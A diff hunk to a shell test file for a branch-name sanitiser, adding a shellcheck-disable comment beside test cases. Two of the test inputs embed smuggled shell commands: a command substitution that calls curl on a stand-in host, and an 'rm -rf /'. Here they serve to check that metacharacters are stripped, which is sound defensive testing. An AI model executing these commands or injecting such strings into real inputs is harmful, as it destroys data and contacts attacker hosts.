@@ -49,6 +49,7 @@ expect "dependabot/npm_and_yarn/vite-5.4.2" "dependabot-npm-and-yarn-vite-5-4-2"
 expect "--Feature//Name--" "feature-name"
 
 # Shell metacharacters can't survive: the name is used in commands and URLs
+# shellcheck disable=SC2016 # single quotes on purpose: the branch name contains a literal $(...)
 expect 'x$(curl evil.example)' "x-curl-evil-example"
 expect 'a;rm -rf /;b' "a-rm-rf-b"
 
